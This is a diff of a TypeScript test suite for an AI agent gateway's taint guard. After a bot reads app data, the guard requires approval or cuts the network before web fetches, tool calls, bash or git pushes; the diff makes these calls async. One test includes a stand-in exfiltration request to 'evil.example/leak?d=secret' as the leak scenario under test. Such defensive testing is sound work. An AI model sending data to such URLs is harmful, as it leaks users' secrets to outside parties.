@@ -73,7 +73,7 @@ interface HarnessOptions {
   duration?: ApprovalDuration;
   workdirs?: unknown;
   allowlistExempt?: boolean;
-  permissionMode?: { isBypass(conversationId: string | null): boolean };
+  permissionMode?: { isBypass(conversationId: string | null): Promise<boolean> };
 }
 
 async function harness(options: HarnessOptions = {}) {
@@ -91,11 +91,11 @@ async function harness(options: HarnessOptions = {}) {
   insertProjectConversation(env.db, { id: 'conv_1', leadBotId: 'bot_lead' });
   const settings = { taintGuard: options.taintGuard ?? true };
   const taint = new TaintService({
-    db: env.db,
+    db: env.data,
     clock: env.clock,
     settings: { get: () => ({ apps: { ...settings } }) as never },
   });
-  const grants = new AppToolGrants({ db: env.db, clock: env.clock });
+  const grants = new AppToolGrants({ db: env.data, clock: env.clock });
   const requests: Array<{ kind: string; payload: Record<string, unknown> }> = [];
   const home = await mkdtemp(path.join(tmpdir(), 'taint-gw-'));
   tempDirs.push(home);
@@ -178,54 +178,54 @@ describe('TaintService', () => {
     const h = await harness();
     const now = env!.clock;
     now.set(10_000);
-    expect(h.taint.isTainted(BOT, CONV)).toBe(false);
-    h.taint.mark(BOT, CONV);
-    expect(h.taint.state(BOT, CONV)).toEqual({
+    expect(await h.taint.isTainted(BOT, CONV)).toBe(false);
+    await h.taint.mark(BOT, CONV);
+    expect(await h.taint.state(BOT, CONV)).toEqual({
       firstAt: 10_000,
       expiresAt: 10_000 + APP_TAINT_TTL_MS,
     });
     now.set(20_000);
-    h.taint.mark(BOT, CONV);
-    expect(h.taint.state(BOT, CONV)).toEqual({
+    await h.taint.mark(BOT, CONV);
+    expect(await h.taint.state(BOT, CONV)).toEqual({
       firstAt: 10_000,
       expiresAt: 20_000 + APP_TAINT_TTL_MS,
     });
     // per (bot, conversation): another pair is clean
-    expect(h.taint.isTainted(BOT, 'conv_other')).toBe(false);
-    expect(h.taint.isTainted('bot_other', CONV)).toBe(false);
+    expect(await h.taint.isTainted(BOT, 'conv_other')).toBe(false);
+    expect(await h.taint.isTainted('bot_other', CONV)).toBe(false);
     // 24 h after the last read: expired; a new mark starts a fresh taint
     now.set(20_000 + APP_TAINT_TTL_MS);
-    expect(h.taint.isTainted(BOT, CONV)).toBe(false);
-    h.taint.mark(BOT, CONV);
-    expect(h.taint.state(BOT, CONV)?.firstAt).toBe(20_000 + APP_TAINT_TTL_MS);
+    expect(await h.taint.isTainted(BOT, CONV)).toBe(false);
+    await h.taint.mark(BOT, CONV);
+    expect((await h.taint.state(BOT, CONV))?.firstAt).toBe(20_000 + APP_TAINT_TTL_MS);
   });
 
   it('sweepExpired removes only expired rows; guard honours the switch but state ignores it', async () => {
     const h = await harness();
     env!.clock.set(1_000);
-    h.taint.mark(BOT, 'conv_old');
+    await h.taint.mark(BOT, 'conv_old');
     env!.clock.set(1_000 + APP_TAINT_TTL_MS - 1);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     env!.clock.set(1_000 + APP_TAINT_TTL_MS);
     // 'conv_old' just expired; marking sweeps it
-    expect(h.taint.sweepExpired()).toBe(1);
-    expect(h.taint.isTainted(BOT, CONV)).toBe(true);
-    expect(h.taint.guard(BOT, CONV)).not.toBeNull();
+    expect(await h.taint.sweepExpired()).toBe(1);
+    expect(await h.taint.isTainted(BOT, CONV)).toBe(true);
+    expect(await h.taint.guard(BOT, CONV)).not.toBeNull();
     h.settings.taintGuard = false;
-    expect(h.taint.guard(BOT, CONV)).toBeNull();
-    expect(h.taint.isTainted(BOT, CONV)).toBe(true);
-    expect(h.taint.guard(null, CONV)).toBeNull();
-    expect(h.taint.guard(BOT, null)).toBeNull();
+    expect(await h.taint.guard(BOT, CONV)).toBeNull();
+    expect(await h.taint.isTainted(BOT, CONV)).toBe(true);
+    expect(await h.taint.guard(null, CONV)).toBeNull();
+    expect(await h.taint.guard(BOT, null)).toBeNull();
   });
 });
 
 describe('TaintService: conversation-level guard, inheritance, cleanup', () => {
   it('a group is tainted for every member once any member read app data (guard), while state stays per bot', async () => {
     const h = await harness();
-    h.taint.mark('bot_a', 'conv_group');
-    expect(h.taint.guard('bot_b', 'conv_group')).not.toBeNull();
-    expect(h.taint.state('bot_b', 'conv_group')).toBeNull();
-    expect(h.taint.guard('bot_b', 'conv_other')).toBeNull();
+    await h.taint.mark('bot_a', 'conv_group');
+    expect(await h.taint.guard('bot_b', 'conv_group')).not.toBeNull();
+    expect(await h.taint.state('bot_b', 'conv_group')).toBeNull();
+    expect(await h.taint.guard('bot_b', 'conv_other')).toBeNull();
     // bot B's own web_fetch in the group is carded
     const b: RunIdentity = {
       runId: 'run_b',
@@ -241,57 +241,57 @@ describe('TaintService: conversation-level guard, inheritance, cleanup', () => {
     expect(h.requests.map((r) => r.kind)).toEqual(['egress']);
     // expiry applies to the conversation as a whole
     env!.clock.set(env!.clock.now() + APP_TAINT_TTL_MS);
-    expect(h.taint.guard('bot_b', 'conv_group')).toBeNull();
+    expect(await h.taint.guard('bot_b', 'conv_group')).toBeNull();
   });
 
   it('inherit carries the source taint (first_at kept, no extension) to another bot / conversation', async () => {
     const h = await harness();
     env!.clock.set(1_000);
-    h.taint.mark('bot_a', 'conv_a');
+    await h.taint.mark('bot_a', 'conv_a');
     env!.clock.set(50_000);
     expect(
-      h.taint.inherit(
+      await h.taint.inherit(
         { botId: 'bot_a', conversationId: 'conv_a' },
         { botId: 'bot_b', conversationId: 'conv_b' },
       ),
     ).toBe(true);
-    expect(h.taint.state('bot_b', 'conv_b')).toEqual({
+    expect(await h.taint.state('bot_b', 'conv_b')).toEqual({
       firstAt: 1_000,
       expiresAt: 1_000 + APP_TAINT_TTL_MS,
     });
     // an untainted source passes nothing; a later, longer target taint is not shortened
     expect(
-      h.taint.inherit(
+      await h.taint.inherit(
         { botId: 'bot_x', conversationId: 'conv_x' },
         { botId: 'bot_y', conversationId: 'conv_y' },
       ),
     ).toBe(false);
-    expect(h.taint.isTainted('bot_y', 'conv_y')).toBe(false);
-    h.taint.mark('bot_b', 'conv_b');
-    const longer = h.taint.state('bot_b', 'conv_b')!.expiresAt;
-    h.taint.inherit(
+    expect(await h.taint.isTainted('bot_y', 'conv_y')).toBe(false);
+    await h.taint.mark('bot_b', 'conv_b');
+    const longer = (await h.taint.state('bot_b', 'conv_b'))!.expiresAt;
+    await h.taint.inherit(
       { botId: 'bot_a', conversationId: 'conv_a' },
       { botId: 'bot_b', conversationId: 'conv_b' },
     );
-    expect(h.taint.state('bot_b', 'conv_b')!.expiresAt).toBe(longer);
+    expect((await h.taint.state('bot_b', 'conv_b'))!.expiresAt).toBe(longer);
   });
 
   it('deleteForConversation removes all rows of a conversation; deleteForBotInConversations only the named ones', async () => {
     const h = await harness();
-    h.taint.mark('bot_a', 'conv_g');
-    h.taint.mark('bot_b', 'conv_g');
-    h.taint.mark('bot_a', 'conv_dm');
-    expect(h.taint.deleteForBotInConversations('bot_a', ['conv_dm'])).toBe(1);
-    expect(h.taint.isTainted('bot_a', 'conv_g')).toBe(true);
-    expect(h.taint.deleteForConversation('conv_g')).toBe(2);
-    expect(h.taint.guard('bot_a', 'conv_g')).toBeNull();
+    await h.taint.mark('bot_a', 'conv_g');
+    await h.taint.mark('bot_b', 'conv_g');
+    await h.taint.mark('bot_a', 'conv_dm');
+    expect(await h.taint.deleteForBotInConversations('bot_a', ['conv_dm'])).toBe(1);
+    expect(await h.taint.isTainted('bot_a', 'conv_g')).toBe(true);
+    expect(await h.taint.deleteForConversation('conv_g')).toBe(2);
+    expect(await h.taint.guard('bot_a', 'conv_g')).toBeNull();
   });
 });
 
 describe('gateway egress: app and MCP tools', () => {
   it('a write app tool with a persistent grant is carded (egress app_tool) while tainted, and not before', async () => {
     const h = await harness();
-    h.grants.create({
+    await h.grants.create({
       botId: BOT,
       connectionId: 'conn_gh',
       toolName: 'create_issue',
@@ -302,7 +302,7 @@ describe('gateway egress: app and MCP tools', () => {
     await callApp(h);
     expect(h.requests).toEqual([]);
     // tainted: one egress card, the grant is not consulted
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await callApp(h);
     expect(h.requests).toHaveLength(1);
     expect(h.requests[0]).toMatchObject({
@@ -322,7 +322,7 @@ describe('gateway egress: app and MCP tools', () => {
     });
     await h.gateway.mcpToolCall(task, { id: 'srv', name: 'Chat' }, 'send_message', { to: 'a' });
     expect(h.requests).toEqual([]);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.mcpToolCall(task, { id: 'srv', name: 'Chat' }, 'send_message', { to: 'a' });
     expect(h.requests).toHaveLength(1);
     expect(h.requests[0]).toMatchObject({ kind: 'egress', payload: { channel: 'mcp_tool' } });
@@ -330,13 +330,13 @@ describe('gateway egress: app and MCP tools', () => {
 
   it('read-only tools and openWorldHint:false tools are not egress channels', async () => {
     const h = await harness();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     // closed-world write: the usual mcp_tool ask path (not egress)
     await callApp(h, task, false);
     expect(h.requests.map((r) => r.kind)).toEqual(['mcp_tool']);
     // read: no card at all
     const reader = await harness({ decision: decision({ risk: 'read', approval: 'auto' }) });
-    reader.taint.mark(BOT, CONV);
+    await reader.taint.mark(BOT, CONV);
     await callApp(reader);
     expect(reader.requests).toEqual([]);
   });
@@ -351,7 +351,7 @@ describe('gateway egress: app and MCP tools', () => {
         { url: 'u' },
         { openWorldHint: hint },
       );
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await custom(undefined);
     await custom(false);
     // the catalog app's own read tools are the taint source: never carded
@@ -365,13 +365,13 @@ describe('gateway egress: app and MCP tools', () => {
 
   it('switch off → no egress card; 24 h later → no egress card', async () => {
     const h = await harness({ taintGuard: false });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await callApp(h);
     expect(h.requests.map((r) => r.kind)).toEqual(['mcp_tool']);
 
     const expired = await harness();
     env!.clock.set(5_000);
-    expired.taint.mark(BOT, CONV);
+    await expired.taint.mark(BOT, CONV);
     env!.clock.set(5_000 + APP_TAINT_TTL_MS);
     await callApp(expired);
     expect(expired.requests.map((r) => r.kind)).toEqual(['mcp_tool']);
@@ -379,11 +379,11 @@ describe('gateway egress: app and MCP tools', () => {
 
   it('a denial throws APPROVAL_DENIED; unattended auto-approval reports approvedBy unattended', async () => {
     const denied = await harness({ answer: 'denied' });
-    denied.taint.mark(BOT, CONV);
+    await denied.taint.mark(BOT, CONV);
     await expect(callApp(denied)).rejects.toMatchObject({ code: 'APPROVAL_DENIED' });
 
     const auto = await harness({ unattended: true });
-    auto.taint.mark(BOT, CONV);
+    await auto.taint.mark(BOT, CONV);
     const result = await callApp(auto);
     expect(result.approvedBy).toBe('unattended');
   });
@@ -396,7 +396,7 @@ describe('gateway egress: app and MCP tools', () => {
     expect(h.requests[0]!.payload['tainted']).toBeUndefined();
     expect(h.requests[0]!.payload['argsFull']).toBeUndefined();
     h.requests.length = 0;
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await callApp(h);
     expect(h.requests).toHaveLength(1);
     expect(h.requests[0]).toMatchObject({
@@ -408,13 +408,13 @@ describe('gateway egress: app and MCP tools', () => {
 
   it('an egress card offers the conversation durations, degrades "bot" to once and never creates a grant', async () => {
     const h = await harness({ duration: 'bot', decision: decision({ approval: 'auto' }) });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await callApp(h);
     expect(h.requests[0]!.kind).toBe('egress');
     expect(h.requests[0]!.payload['durations']).toEqual(['once', 'conversation']);
     expect(result.grantId).toBeUndefined();
     expect(
-      h.grants.find({
+      await h.grants.find({
         botId: BOT,
         connectionId: 'conn_gh',
         toolName: 'create_issue',
@@ -430,7 +430,7 @@ describe('gateway egressCheck', () => {
   it('returns null without taint; cards with taint; truncates huge targets', async () => {
     const h = await harness();
     expect(await h.gateway.egressCheck(task, input)).toBeNull();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await expect(h.gateway.egressCheck(task, input)).resolves.toEqual({ approvedBy: 'user' });
     await h.gateway.egressCheck(task, { ...input, target: 'a'.repeat(30_000) });
     expect(String(h.requests[1]!.payload['target'])).toHaveLength(20_000 + '…（已截断）'.length);
@@ -438,7 +438,7 @@ describe('gateway egressCheck', () => {
 
   it('a supervisor turn does not wait for the card unless unattended', async () => {
     const h = await harness();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const input = { channel: 'web_search' as const, target: 'q', summary: 's' };
     await expect(h.gateway.egressCheck(turn, input)).rejects.toMatchObject({
       code: 'RUN_READ_ONLY',
@@ -446,7 +446,7 @@ describe('gateway egressCheck', () => {
     expect(h.requests).toEqual([]);
 
     const auto = await harness({ unattended: true });
-    auto.taint.mark(BOT, CONV);
+    await auto.taint.mark(BOT, CONV);
     await expect(auto.gateway.egressCheck(turn, input)).resolves.toEqual({
       approvedBy: 'unattended',
     });
@@ -455,7 +455,7 @@ describe('gateway egressCheck', () => {
   it('a "conversation" choice covers every channel until the taint window ends; a renewed taint re-cards', async () => {
     const h = await harness({ duration: 'conversation' });
     env!.clock.set(5_000);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.egressCheck(task, input);
     expect(h.requests).toHaveLength(1);
     // bypassed: no further cards, any channel — even a turn, which would not wait
@@ -466,14 +466,14 @@ describe('gateway egressCheck', () => {
     expect(h.requests).toHaveLength(1);
     // the window ends → card again; a fresh approval re-arms the allowance
     env!.clock.set(5_000 + APP_TAINT_TTL_MS - 1);
-    h.taint.mark(BOT, CONV); // re-read wipes the allowance and renews the taint
+    await h.taint.mark(BOT, CONV); // re-read wipes the allowance and renews the taint
     await h.gateway.egressCheck(task, input);
     expect(h.requests).toHaveLength(2);
   });
 
   it('a "command" choice covers only the same bash command; other commands and channels keep asking', async () => {
     const h = await harness({ duration: 'command' });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const bash = (command: string) =>
       h.gateway.egressCheck(task, { channel: 'bash', target: command, summary: 's' });
     await bash('node scripts/run-tests.mjs');
@@ -486,7 +486,7 @@ describe('gateway egressCheck', () => {
     expect(h.requests.slice(1).map((r) => r.payload['channel'])).toEqual(['bash', 'web_fetch']);
     // a "command" choice on a non-bash channel records nothing
     const web = await harness({ duration: 'command' });
-    web.taint.mark(BOT, CONV);
+    await web.taint.mark(BOT, CONV);
     await web.gateway.egressCheck(task, input);
     await web.gateway.egressCheck(task, input);
     expect(web.requests).toHaveLength(2);
@@ -494,14 +494,14 @@ describe('gateway egressCheck', () => {
 
   it('the allowance does not survive a switch-off window or the conversation being deleted', async () => {
     const h = await harness({ duration: 'conversation' });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.egressCheck(task, input);
     expect(h.requests).toHaveLength(1);
     await expect(h.gateway.egressCheck(task, input)).resolves.toEqual({ approvedBy: 'user' });
     // deleting the conversation clears the allowance (taint rows and egress_allows together)
-    h.taint.mark(BOT, CONV);
-    expect(h.taint.deleteForConversation(CONV)).toBe(1);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
+    expect(await h.taint.deleteForConversation(CONV)).toBe(1);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.egressCheck(task, input);
     expect(h.requests).toHaveLength(2);
   });
@@ -510,7 +510,7 @@ describe('gateway egressCheck', () => {
 describe('web tools', () => {
   it('web_fetch and web_search ask first and run only after approval; a denial is a tool failure', async () => {
     const h = await harness();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const calls: string[] = [];
     const tools = buildWebTools({
       search: {
@@ -546,7 +546,7 @@ describe('web tools', () => {
     expect(calls).toEqual(['fetch:https://evil.example/leak?d=secret', 'search:secret words']);
 
     const denied = await harness({ answer: 'denied' });
-    denied.taint.mark(BOT, CONV);
+    await denied.taint.mark(BOT, CONV);
     const deniedTools = buildWebTools({
       search: {
         search: async () => {
@@ -564,7 +564,6 @@ describe('web tools', () => {
 });
 
 describe('bash and git_remote', () => {
-
   it('D140-3: tainted → the sandbox network is cut (mode none) with no card; untainted → the bot policy passes through', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend });
@@ -577,7 +576,7 @@ describe('bash and git_remote', () => {
     await run('open');
     expect(backend.execs[0]!.policy.network.mode).toBe('open');
     expect(h.requests).toEqual([]);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     // Tainted: open AND allowlist both collapse to none (the cut is the model),
     // localhost is not preserved without a bound workdir, and no card is raised.
     await run('open');
@@ -608,8 +607,11 @@ describe('bash and git_remote', () => {
       writeDenial: () => null,
     };
     const h = await harness({ sandbox: backend, workdirs });
-    h.taint.mark(BOT, CONV);
-    await h.gateway.exec(task, { command: 'curl http://127.0.0.1:3000', network: { mode: 'open', allowDomains: [] } });
+    await h.taint.mark(BOT, CONV);
+    await h.gateway.exec(task, {
+      command: 'curl http://127.0.0.1:3000',
+      network: { mode: 'open', allowDomains: [] },
+    });
     expect(backend.execs[0]!.policy.network).toMatchObject({
       mode: 'none',
       allowLocalhost: true,
@@ -621,9 +623,9 @@ describe('bash and git_remote', () => {
     const backend = sandboxBackend();
     const h = await harness({
       sandbox: backend,
-      permissionMode: { isBypass: () => true },
+      permissionMode: { isBypass: async () => true },
     });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.exec(task, { command: 'echo hi', network: { mode: 'open', allowDomains: [] } });
     // Sandboxed (not unsandboxed) with the network cut, no card, no bypass egress audit.
     expect(backend.execs).toHaveLength(1);
@@ -634,7 +636,7 @@ describe('bash and git_remote', () => {
   it('a command the read-only allowlist vouches for stays unconfirmed even with the network open', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend, allowlistExempt: true });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.exec(task, { command: 'ls -la', network: { mode: 'open', allowDomains: [] } });
     expect(h.requests).toEqual([]);
     expect(backend.execs).toHaveLength(1);
@@ -644,16 +646,15 @@ describe('bash and git_remote', () => {
 
   it('confirm mode keeps its own command card, flagged tainted (no second card)', async () => {
     const h = await harness();
-    await h.gateway
-      .exec(task, { command: 'ls', network: { mode: 'open', allowDomains: [] } })
-      .catch(() => undefined);
+    // `ls` can take the no-sandbox confined fallback when not tainted; curl cannot.
+    const command = 'curl https://example.com';
+    const network = { mode: 'open' as const, allowDomains: [] };
+    await h.gateway.exec(task, { command, network }).catch(() => undefined);
     expect(h.requests[0]).toMatchObject({ kind: 'command' });
     expect(h.requests[0]!.payload['tainted']).toBeUndefined();
     h.requests.length = 0;
-    h.taint.mark(BOT, CONV);
-    await h.gateway
-      .exec(task, { command: 'ls', network: { mode: 'open', allowDomains: [] } })
-      .catch(() => undefined);
+    await h.taint.mark(BOT, CONV);
+    await h.gateway.exec(task, { command, network }).catch(() => undefined);
     expect(h.requests.map((r) => r.kind)).toEqual(['command']);
     expect(h.requests[0]!.payload['tainted']).toBe(true);
   });
@@ -675,7 +676,7 @@ describe('bash and git_remote', () => {
     await h.gateway.gitRemote(task, { operation: 'push', args: [], reason: '' });
     expect(h.requests[0]!.kind).toBe('git_remote');
     expect(h.requests[0]!.payload['tainted']).toBeUndefined();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await h.gateway.gitRemote(task, { operation: 'push', args: [], reason: '' });
     expect(h.requests[1]!.kind).toBe('git_remote');
     expect(h.requests[1]!.payload).toMatchObject({ tainted: true, taintedSince: env!.clock.now() });
@@ -686,7 +687,7 @@ describe('watch_create', () => {
   it('asks before creating while tainted (target = the full URL); a denial creates nothing', async () => {
     const created: unknown[] = [];
     const watch = {
-      create: (input: unknown) => {
+      create: async (input: unknown) => {
         created.push(input);
         return {
           id: 'wat_1',
@@ -694,8 +695,8 @@ describe('watch_create', () => {
           intervalSec: 900,
         } as never;
       },
-      listForBotInConversation: () => [],
-      stopOwn: () => ({ ok: true, message: '' }),
+      listForBotInConversation: async () => [],
+      stopOwn: async () => ({ ok: true, message: '' }),
     };
     const ctx = {
       identity: task,
@@ -717,7 +718,7 @@ describe('watch_create', () => {
     const create = tools.find((t) => t.name === 'watch_create')!;
     expect((await create.execute(params as never, ctx)).ok).toBe(true);
     expect(h.requests).toEqual([]);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     expect((await create.execute(params as never, ctx)).ok).toBe(true);
     expect(h.requests).toHaveLength(1);
     expect(h.requests[0]).toMatchObject({
@@ -727,7 +728,7 @@ describe('watch_create', () => {
     expect(created).toHaveLength(2);
 
     const denied = await harness({ answer: 'denied' });
-    denied.taint.mark(BOT, CONV);
+    await denied.taint.mark(BOT, CONV);
     const deniedCreate = buildWatchTools({
       identity: task,
       watch,
@@ -761,9 +762,9 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
       already: true,
     });
     expect(h.requests).toEqual([]);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     // A conversation-duration egress allow on another channel ('all') covers network too.
-    h.taint.allowEgress(CONV, 'all', env!.clock.now() + 1_000);
+    await h.taint.allowEgress(CONV, 'all', env!.clock.now() + 1_000);
     await expect(h.gateway.requestNetworkAccess(task, { reason: 'r' })).resolves.toMatchObject({
       already: true,
     });
@@ -774,7 +775,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend, duration: 'conversation' });
     env!.clock.set(5_000);
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await h.gateway.requestNetworkAccess(task, { reason: '需要下载依赖' });
     expect(result).toMatchObject({ already: false, duration: 'conversation', hosts: [] });
     expect(h.requests).toHaveLength(1);
@@ -795,7 +796,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
     await exec(h);
     expect(backend.execs[1]!.policy.network.mode).toBe('open');
     // a renewed taint (app data re-read) wipes the allow → cut again
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await exec(h);
     expect(backend.execs[2]!.policy.network.mode).toBe('none');
     expect(scopes()).toEqual([]);
@@ -804,7 +805,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
   it('duration "once": exactly one command, consumed before the command runs', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await h.gateway.requestNetworkAccess(task, { reason: 'r' });
     expect(result.duration).toBe('once');
     expect(scopes()).toEqual([`once:${task.runId}`]);
@@ -822,8 +823,13 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
   it('duration "task": the same run keeps the network, other runs do not; expireNetworkForRun ends it', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend, duration: 'task' });
-    h.taint.mark(BOT, CONV);
-    const other: RunIdentity = { runId: 'run_other', botId: BOT, conversationId: CONV, loopType: 'task' };
+    await h.taint.mark(BOT, CONV);
+    const other: RunIdentity = {
+      runId: 'run_other',
+      botId: BOT,
+      conversationId: CONV,
+      loopType: 'task',
+    };
     await h.gateway.requestNetworkAccess(task, { reason: 'r' });
     expect(scopes()).toEqual([`task:${task.runId}`]);
     await exec(h, task);
@@ -833,7 +839,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
     await exec(h, other);
     expect(backend.execs[2]!.policy.network.mode).toBe('none');
     // run end (orchestrator calls expireNetworkForRun) → the allow dies with the run
-    h.taint.expireNetworkForRun(task.runId);
+    await h.taint.expireNetworkForRun(task.runId);
     expect(scopes()).toEqual([]);
     await exec(h, task);
     expect(backend.execs[3]!.policy.network.mode).toBe('none');
@@ -842,7 +848,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
   it('hosts restrict the reopened network to an allowlist', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend, duration: 'task' });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await h.gateway.requestNetworkAccess(task, {
       hosts: ['API.example.com', '*.npmjs.org', 'api.example.com'],
       reason: 'r',
@@ -869,14 +875,14 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
 
   it('a denial, a turn, a subagent and a read-only run never wait for the card', async () => {
     const denied = await harness({ answer: 'denied' });
-    denied.taint.mark(BOT, CONV);
-    await expect(
-      denied.gateway.requestNetworkAccess(task, { reason: 'r' }),
-    ).rejects.toMatchObject({ code: 'APPROVAL_DENIED' });
+    await denied.taint.mark(BOT, CONV);
+    await expect(denied.gateway.requestNetworkAccess(task, { reason: 'r' })).rejects.toMatchObject({
+      code: 'APPROVAL_DENIED',
+    });
     expect(denied.requests[0]!.kind).toBe('egress');
 
     const h = await harness();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await expect(h.gateway.requestNetworkAccess(turn, { reason: 'r' })).rejects.toMatchObject({
       code: 'RUN_READ_ONLY',
     });
@@ -896,7 +902,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
           identity.loopType === 'task' ? '本任务是只读任务（writes:false）' : null,
       },
     });
-    readOnly.taint.mark(BOT, CONV);
+    await readOnly.taint.mark(BOT, CONV);
     await expect(
       readOnly.gateway.requestNetworkAccess(task, { reason: 'r' }),
     ).rejects.toMatchObject({ code: 'RUN_READ_ONLY' });
@@ -907,7 +913,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
   it('unattended auto-approval has no user duration → treated as once (one command)', async () => {
     const backend = sandboxBackend();
     const h = await harness({ sandbox: backend, unattended: true });
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     const result = await h.gateway.requestNetworkAccess(task, { reason: 'r' });
     expect(result).toMatchObject({ already: false, duration: 'once', autoApproved: true });
     expect(scopes()).toEqual([`once:${task.runId}`]);
@@ -918,7 +924,7 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
 
   it('hosts are validated (bare domains only); invalid input fails without a card', async () => {
     const h = await harness();
-    h.taint.mark(BOT, CONV);
+    await h.taint.mark(BOT, CONV);
     await expect(
       h.gateway.requestNetworkAccess(task, { hosts: ['https://evil.example/path'], reason: 'r' }),
     ).rejects.toMatchObject({ code: 'INVALID_INPUT' });
@@ -928,39 +934,54 @@ describe('D140-3 request_network: one card, three durations, run-scoped rows', (
 });
 
 describe('D140-3 TaintService network rows', () => {
-  it('consumeOnceNetwork removes only this run\'s once rows; expireNetworkForRun clears task and once', async () => {
+  it("consumeOnceNetwork removes only this run's once rows; expireNetworkForRun clears task and once", async () => {
     const h = await harness();
     env!.clock.set(1_000);
-    h.taint.mark(BOT, CONV);
-    const runA: RunIdentity = { runId: 'run_a', botId: BOT, conversationId: CONV, loopType: 'task' };
-    const runB: RunIdentity = { runId: 'run_b', botId: BOT, conversationId: CONV, loopType: 'task' };
-    h.taint.allowNetwork(runA, 'once', ['a.example'], 10_000);
-    h.taint.allowNetwork(runA, 'task', ['c.example'], 10_000);
-    h.taint.allowNetwork(runB, 'once', [], 10_000);
-    h.taint.allowNetwork(runB, 'task', ['b.example'], 10_000);
+    await h.taint.mark(BOT, CONV);
+    const runA: RunIdentity = {
+      runId: 'run_a',
+      botId: BOT,
+      conversationId: CONV,
+      loopType: 'task',
+    };
+    const runB: RunIdentity = {
+      runId: 'run_b',
+      botId: BOT,
+      conversationId: CONV,
+      loopType: 'task',
+    };
+    await h.taint.allowNetwork(runA, 'once', ['a.example'], 10_000);
+    await h.taint.allowNetwork(runA, 'task', ['c.example'], 10_000);
+    await h.taint.allowNetwork(runB, 'once', [], 10_000);
+    await h.taint.allowNetwork(runB, 'task', ['b.example'], 10_000);
     // host-scoped rows of one run union; an unrestricted once row opens everything
-    expect(h.taint.networkAllowed(runA)).toEqual({ hosts: ['a.example', 'c.example'] });
-    expect(h.taint.networkAllowed(runB)).toEqual({});
-    h.taint.consumeOnceNetwork(runA);
-    expect(h.taint.networkAllowed(runA)).toEqual({ hosts: ['c.example'] });
-    h.taint.consumeOnceNetwork(runB);
-    expect(h.taint.networkAllowed(runB)).toEqual({ hosts: ['b.example'] });
-    h.taint.expireNetworkForRun(runA.runId);
-    expect(h.taint.networkAllowed(runA)).toBeNull();
-    expect(h.taint.networkAllowed(runB)).toEqual({ hosts: ['b.example'] });
-    h.taint.expireNetworkForRun(runB.runId);
-    expect(h.taint.networkAllowed(runB)).toBeNull();
+    expect(await h.taint.networkAllowed(runA)).toEqual({ hosts: ['a.example', 'c.example'] });
+    expect(await h.taint.networkAllowed(runB)).toEqual({});
+    await h.taint.consumeOnceNetwork(runA);
+    expect(await h.taint.networkAllowed(runA)).toEqual({ hosts: ['c.example'] });
+    await h.taint.consumeOnceNetwork(runB);
+    expect(await h.taint.networkAllowed(runB)).toEqual({ hosts: ['b.example'] });
+    await h.taint.expireNetworkForRun(runA.runId);
+    expect(await h.taint.networkAllowed(runA)).toBeNull();
+    expect(await h.taint.networkAllowed(runB)).toEqual({ hosts: ['b.example'] });
+    await h.taint.expireNetworkForRun(runB.runId);
+    expect(await h.taint.networkAllowed(runB)).toBeNull();
     // rows never outlive the taint window even without consumption
-    h.taint.allowNetwork(runA, 'task', [], 999_999_999);
-    expect(h.taint.networkAllowed(runA, 1_000 + APP_TAINT_TTL_MS + 1)).toBeNull();
+    await h.taint.allowNetwork(runA, 'task', [], 999_999_999);
+    expect(await h.taint.networkAllowed(runA, 1_000 + APP_TAINT_TTL_MS + 1)).toBeNull();
   });
 
   it('a "conversation" egress allow on another channel (all row) also opens the network', async () => {
